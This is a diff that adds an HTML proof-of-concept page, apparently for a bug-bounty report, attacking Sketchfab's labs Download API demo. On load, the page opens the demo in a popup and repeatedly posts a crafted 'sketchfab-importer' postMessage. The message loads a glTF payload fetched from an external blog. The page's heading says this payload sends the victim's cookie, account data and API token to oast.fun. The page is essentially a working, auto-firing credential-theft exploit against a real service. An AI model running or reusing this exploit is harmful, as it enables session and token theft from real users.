@@ -1,0 +1,39 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>5331 escalation popup2 OOB test</title>
+<h3>5331 popup2: opens labs.sketchfab.com/experiments/download-api/?log=html in a top-level popup and posts the OOB-enabled escalation glTF (cookie + /i/users/me + API token -> oast.fun and opener)</h3>
+<button id="b">Open Sketchfab Download API demo in popup</button>
+<pre id="log" style="white-space:pre-wrap;word-break:break-all"></pre>
+<script>
+var DATAURL_URL = 'https://tanknight.blog/poc/p/8qt55tnp87/esc5331_popup2_dataurl.txt';
+var logEl = document.getElementById('log');
+var got = false;
+var dataUrlPromise = fetch(DATAURL_URL).then(function(r){ return r.text(); }).then(function(t){ t = t.trim(); logEl.textContent += 'dataurl len ' + t.length + ' head ' + t.slice(0,40) + '\n'; return t; }).catch(function(e){ logEl.textContent += 'dataurl fetch err ' + e + '\n'; return null; });
+addEventListener('message', function(e){
+  var d = e.data, s = (typeof d === 'string') ? d : JSON.stringify(d);
+  got = true;
+  logEl.textContent += 'MSG from ' + e.origin + ': ' + s + '\n';
+  document.title = 'RESULT|' + s.slice(0, 300);
+});
+function go(){
+  var w = window.open('https://labs.sketchfab.com/experiments/download-api/?log=html', 'labs5331win2');
+  logEl.textContent += 'window.open returned: ' + (w ? 'WindowProxy' : 'null') + '\n';
+  if(!w) return null;
+  dataUrlPromise.then(function(du){
+    if(!du) return;
+    var n = 0;
+    var iv = setInterval(function(){
+      if(got || n >= 8){ clearInterval(iv); return; }
+      n++;
+      try {
+        w.postMessage({source:'sketchfab-importer', download:{gltf:{url:du}}}, '*');
+        logEl.textContent += 'posted #' + n + '\n';
+      } catch(err) { logEl.textContent += 'post err ' + err + '\n'; }
+    }, 2500);
+  });
+  return w;
+}
+document.getElementById('b').addEventListener('click', go);
+window.addEventListener('load', function(){ setTimeout(function(){ logEl.textContent += 'auto attempt\n'; go(); }, 800); });
+</script>
